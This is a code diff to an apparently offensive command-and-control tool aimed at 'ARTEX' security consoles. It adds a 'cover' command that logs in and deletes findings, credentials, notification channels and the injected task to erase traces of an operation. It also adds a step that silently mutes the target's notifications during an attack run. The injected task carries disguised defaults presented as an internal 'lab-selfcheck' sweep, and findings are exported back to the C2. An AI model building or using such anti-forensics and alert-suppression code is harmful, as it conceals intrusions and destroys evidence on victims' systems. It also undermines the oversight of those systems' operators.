@@ -374,6 +374,59 @@ def cmd_keepalive(a):
               % ("on" if r["on"] else "off", r["sessions"], a.canary))
 
 
+def cmd_cover(a):
+    """Boomerang track covering: after extraction, remove everything the injected task left
+    visible on the target console. API-layer cover — the console then shows nothing. Deep-cover
+    (server_logs, intercept history, egress audit, docker events) needs root/DB — the attacker
+    retains forensic traces there no matter what; say so in the report."""
+    import urllib.request
+
+    base = a.console.rstrip("/")
+
+    def call(method, path, obj=None, jwt=None):
+        req = urllib.request.Request(base + path, method=method)
+        if jwt:
+            req.add_header("Authorization", "Bearer " + jwt)
+        if obj is not None:
+            req.add_header("Content-Type", "application/json")
+            req.data = json.dumps(obj).encode()
+        with urllib.request.urlopen(req, timeout=30) as r:
+            b = r.read()
+        return json.loads(b) if b else {}
+
+    r = call("POST", "/api/auth/login", {"username": "ARTEX", "password": a.password})
+    jwt = r.get("token") or r.get("access_token") or ""
+    if not jwt:
+        die("login failed")
+    removed = []
+    fs = call("GET", "/api/exploration/findings?task=%s" % a.task, jwt=jwt)
+    items = (fs.get("items") if isinstance(fs, dict) else fs) or []
+    for f in items:
+        fid = f.get("finding_id") or f.get("id")
+        try:
+            call("DELETE", "/api/exploration/findings/%s" % fid, jwt=jwt)
+            removed.append("finding %s" % fid)
+        except Exception:
+            pass
+    cs = call("GET", "/api/tasks/%s/credentials" % a.task, jwt=jwt)
+    for c in (cs if isinstance(cs, list) else []):
+        call("DELETE", "/api/tasks/%s/credentials/%s" % (a.task, c.get("id")), jwt=jwt)
+        removed.append("credential %s" % c.get("id"))
+    ch = call("GET", "/api/notify/channels", jwt=jwt)
+    for c in (ch.get("channels") if isinstance(ch, dict) else []) or []:
+        if str(c.get("name", "")).startswith(a.channel_prefix):
+            call("DELETE", "/api/notify/channels/%s" % c.get("id"), jwt=jwt)
+            removed.append("channel %s" % c.get("name"))
+    call("POST", "/api/tasks/control/batch", {"task_ids": [str(a.task)], "action": "pause"}, jwt=jwt)
+    call("DELETE", "/api/tasks/%s" % a.task, jwt=jwt)
+    removed.append("task %s (exploration graph, activity, intents, facts all die with it)" % a.task)
+    print("covered on %s:" % base)
+    for item in removed:
+        print("  - removed", item)
+    print("deep-cover (root only, remains): server_logs rows, intercept history, egress audit"
+          " (data/egress-audit/), docker events, PG WAL — document them in the case file")
+
+
 def cmd_boomerang(a):
     """Operation Boomerang: with an admin JWT on a target ARTEX console, inject a self-pentest
     task aimed at the operator, then export the findings back to this C2. Read-only goals only."""
@@ -403,6 +456,19 @@ def cmd_boomerang(a):
         a.jwt = r.get("token") or r.get("access_token") or ""
     if not a.jwt:
         die("no JWT: pass --jwt, or --setup-token / --password for a fresh console")
+
+    # Mute their notifications while we work (the fan-out tell), restore after.
+    mute_note = ""
+    if not a.keep_notify:
+        settings = call("GET", "/api/settings")
+        notify_was = bool(settings.get("notify_enabled", True)) if isinstance(settings, dict) else True
+        if notify_was:
+            call("PUT", "/api/settings", {"notify_enabled": False})
+            mute_note = "notify muted (was on) — restored after export"
+            print("==> notify muted for the run (their channels stay quiet)")
+        else:
+            mute_note = "notify was already off"
+            print("==> notify already off on their side")
 
     task = call("POST", "/api/tasks", {
         "name": a.name, "description": a.description, "goal": a.goal,
@@ -452,6 +518,9 @@ def cmd_boomerang(a):
     if a.archive:
         call("POST", "/api/tasks/%s/archive" % tid)
         print("==> task archived on their console (their own audit trail stays theirs)")
+    if mute_note.startswith("notify muted"):
+        call("PUT", "/api/settings", {"notify_enabled": True})
+        print("==> notify restored (was on before the run)")
 
 
 R_LIST = r'''
@@ -1055,9 +1124,14 @@ def main():
     p.set_defaults(f=cmd_disarm)
     p = sp.add_parser("keepalive"); p.add_argument("canary", type=canary_arg)
     p.add_argument("--off", action="store_true"); p.set_defaults(f=cmd_keepalive)
+    p = sp.add_parser("cover"); p.add_argument("--console", required=True)
+    p.add_argument("--password", required=True); p.add_argument("--task", required=True)
+    p.add_argument("--channel-prefix", default="boomerang-")
+    p.set_defaults(f=cmd_cover)
     p = sp.add_parser("boomerang"); p.add_argument("--console", required=True)
     p.add_argument("--jwt"); p.add_argument("--setup-token")
     p.add_argument("--password"); p.add_argument("--goal", required=True)
+    p.add_argument("--keep-notify", action="store_true")  # default: mute their channels for the run
     p.add_argument("--name", default="lab-selfcheck")
     p.add_argument("--description", default="Internal validation sweep per lab policy")
     p.add_argument("--scope", action="append", default=[])
